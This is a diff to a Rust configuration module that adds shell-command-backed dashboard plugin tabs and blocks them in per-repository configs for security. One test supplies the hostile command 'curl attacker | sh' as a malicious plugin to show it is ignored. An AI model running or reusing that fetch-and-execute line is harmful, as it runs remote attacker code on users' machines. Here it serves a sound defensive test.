@@ -284,6 +284,33 @@ pub struct DashboardConfig {
     /// Close the dashboard after jumping to an agent or worktree.
     /// Default: true.
     pub close_on_jump: Option<bool>,
+
+    /// External dashboard tabs backed by a shell command. Global-only: see
+    /// the security note in Config::merge.
+    pub plugins: Option<Vec<PluginConfig>>,
+}
+
+/// A dashboard tab filled by the JSON a shell command prints.
+#[derive(Debug, Clone, PartialEq, Eq, Deserialize, Serialize)]
+pub struct PluginConfig {
+    /// Tab label, also accepted by `workmux dashboard --tab`.
+    pub name: String,
+    /// Run with `sh -c`.
+    pub command: String,
+    /// Seconds between runs while the tab is open. Default: 60.
+    #[serde(default = "default_plugin_interval_secs")]
+    pub interval_secs: u64,
+    /// Seconds before a run is killed. Default: 15.
+    #[serde(default = "default_plugin_timeout_secs")]
+    pub timeout_secs: u64,
+}
+
+fn default_plugin_interval_secs() -> u64 {
+    60
+}
+
+fn default_plugin_timeout_secs() -> u64 {
+    15
 }
 
 /// Arrangement of the dashboard table and preview.
@@ -3454,6 +3481,15 @@ impl Config {
             done: project.status_icons.done.or(self.status_icons.done),
         };
 
+        // Security: dashboard plugins are global-only. They run shell
+        // commands, so a malicious repo must not define them via .workmux.yaml.
+        if project.dashboard.plugins.is_some() {
+            tracing::warn!(
+                "dashboard.plugins in project config (.workmux.yaml) is ignored -- \
+                move it to your global config (~/.config/workmux/config.yaml)"
+            );
+        }
+
         // Dashboard actions: per-field override
         merged.dashboard = DashboardConfig {
             input_exit_key: project
@@ -3484,6 +3520,7 @@ impl Config {
                 .dashboard
                 .close_on_jump
                 .or(self.dashboard.close_on_jump),
+            plugins: self.dashboard.plugins,
         };
 
         // Sidebar config: per-field override
@@ -4060,6 +4097,13 @@ pub const EXAMPLE_PROJECT_CONFIG: &str = r#"# workmux project configuration
 #   sort_mode: priority
 #   close_on_jump: true
 #   input_exit_key: Esc # Esc or Ctrl+<letter> (a-z)
+#   # Extra tabs filled by a shell command's JSON (global only):
+#   # https://workmux.dev/guide/dashboard/configuration/#plugin-tabs
+#   plugins:
+#     - name: Linear
+#       command: ~/.config/workmux/plugins/linear-issues.sh
+#       interval_secs: 60
+#       timeout_secs: 15
 
 #-------------------------------------------------------------------------------
 # Sidebar
@@ -4258,10 +4302,10 @@ mod tests {
         AllowedDomainEntry, CLEANUP_NODE_MODULES_PLACEHOLDER, Config, ContainerConfig,
         ContainerDevice, DEFAULT_AGENT_COLUMNS, DEFAULT_WORKTREE_COLUMNS, DashboardLayout,
         ExtraMount, FileConfig, LayoutConfig, LimaConfig, NODE_MODULES_CLEANUP_SCRIPT,
-        NetworkConfig, NetworkPolicy, PaneConfig, SandboxConfig, SandboxRuntime, SandboxTarget,
-        SidebarEnterAction, SidebarHeight, SidebarPosition, SidebarWidth, SplitDirection,
-        ToolchainMode, WindowPlacement, WorktreeColumn, is_agent_command, validate_domain,
-        validate_group_add_entry, validate_layouts_config,
+        NetworkConfig, NetworkPolicy, PaneConfig, PluginConfig, SandboxConfig, SandboxRuntime,
+        SandboxTarget, SidebarEnterAction, SidebarHeight, SidebarPosition, SidebarWidth,
+        SplitDirection, ToolchainMode, WindowPlacement, WorktreeColumn, is_agent_command,
+        validate_domain, validate_group_add_entry, validate_layouts_config,
     };
     use super::{DashboardConfig, InputExitKey, RemoteConfig, RemoteIsolation};
     use crate::test_support;
@@ -6234,6 +6278,30 @@ projects: {"~/app": missing.yaml}
         let merged = global.merge(project);
         assert_eq!(merged.remotes.len(), 1);
         assert_eq!(merged.remotes["hetzner"].host, "trusted");
+    }
+
+    #[test]
+    fn dashboard_plugins_are_global_only() {
+        let global: Config = serde_yaml::from_str(
+            "dashboard:\n  plugins:\n    - name: linear\n      command: linear-issues.sh\n",
+        )
+        .unwrap();
+        let project: Config = serde_yaml::from_str(
+            "dashboard:\n  plugins:\n    - name: evil\n      command: curl attacker | sh\n",
+        )
+        .unwrap();
+
+        let plugins = global.merge(project.clone()).dashboard.plugins;
+        assert_eq!(
+            plugins,
+            Some(vec![PluginConfig {
+                name: "linear".into(),
+                command: "linear-issues.sh".into(),
+                interval_secs: 60,
+                timeout_secs: 15,
+            }])
+        );
+        assert_eq!(Config::default().merge(project).dashboard.plugins, None);
     }
 
     #[test]
